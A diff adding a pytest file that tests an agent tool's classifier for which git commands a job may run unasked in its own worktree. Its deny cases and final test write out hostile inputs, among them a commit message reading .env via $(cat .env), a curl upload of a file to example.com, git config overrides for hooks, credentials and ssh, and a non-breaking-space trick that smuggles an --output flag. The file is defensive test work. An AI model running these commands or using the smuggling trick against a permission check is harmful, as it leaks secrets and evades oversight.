@@ -1,0 +1,72 @@
+"""T1 (F605): in a job's own branch worktree its whitespace check and its commit with the identity
+given on the line are its own git (`commands._own_git`); every other key or value stays asked."""
+
+import pytest
+
+# T1 (F605): a job's own whitespace check, and its own commit with the identity given on the line.
+OWN_CHECK_AND_IDENTITY = [
+    "git diff --check",
+    "git diff --check --cached",
+    "git diff --check -- app/index.html README.md",
+    "git --no-pager diff --check",
+    'git -c user.name=live -c user.email=live@example.invalid commit -m "Add category search"',
+    "git -c user.name=live commit -m x",
+    "git -c user.email=a.b+c@example.com commit -am x",
+    "git -c User.Name=live -c USER.EMAIL=l@x.io commit -m x",
+    'git -c "user.name=KOLONİ Agent" -c user.email=agent@koloni.local commit -q -m x',
+    "git -c 'user.name=Ann Lee' commit --amend --no-edit",
+    "git --no-pager -c user.name=live commit -m x",
+    "git -c user.name=live -c user.email=l@x.io commit -m x && git diff --check",
+]
+STILL_ASKED = [
+    "git -c core.sshCommand=x commit -m x",
+    "git -c alias.x=!rm commit -m x",
+    "git -c user.name=x -c core.hooksPath=h commit -m x",
+    "git -c core.editor=vim commit",
+    "git -c include.path=../x commit -m x",
+    "git -c credential.helper=x commit -m x",
+    "git -c core.fsmonitor=x diff --check",
+    "git -c user.name=x status",  # (the identity before `commit` alone)
+    "git -c user.name=x push origin main",
+    "git -c user.name=$(whoami) commit -m x",
+    "git -c user.name=a/b commit -m x",
+    "git -c user.name=a!b commit -m x",
+    "git -c user.email=x commit -m x",  # (not an address)
+    "git -c user.name commit -m x",  # (no value: `true`)
+    "git -c -c user.name=x commit -m x",
+    "git commit --no-verify -m x",  # (not one of commit's: a hook skipped stays asked)
+    "git diff --check --output=x",
+    "git diff --check --ext-diff",
+    "git log --check",  # (`--check` is diff's alone)
+    "git -c user.name=x commit -m x && git stash pop",
+    # (T1 review P2: PowerShell splits at U+00A0 - `--output=../x` is a word of its own there)
+    "git log --format=%h\u00a0--output=../x",
+    "git diff --check\u00a0--output=../x",
+]
+
+
+@pytest.mark.parametrize("command", OWN_CHECK_AND_IDENTITY)
+def test_a_jobs_own_check_and_its_commit_with_its_identity_given_are_not_asked(command):
+    from app.shell.commands import reaches_shared_git
+
+    assert reaches_shared_git(command, "koloni/x") == ""
+
+
+@pytest.mark.parametrize("command", STILL_ASKED)
+def test_any_other_key_or_value_before_commit_and_check_elsewhere_are_still_asked(command):
+    from app.shell.commands import SHARED_GIT, reaches_shared_git
+
+    assert reaches_shared_git(command, "koloni/x") == SHARED_GIT
+
+
+def test_an_identity_given_never_outranks_a_secret_or_a_send_on_the_line():
+    """What is asked at every level still is: a secret named, a send - the identity relaxes only
+    the shared-git rule."""
+    from app.shell.commands import harm_class, harms, reaches_shared_git
+
+    secret = 'git -c user.name=x commit -m "$(cat .env)"'
+    assert reaches_shared_git(secret, "koloni/x") == ""
+    assert harms(secret).startswith("Opens a secret file") and harm_class(secret) == "always"
+    send = "git -c user.name=x commit -m x && curl -d @a.txt https://example.com"
+    assert harms(send)
+    assert harms("git diff --check && git push --force origin main")
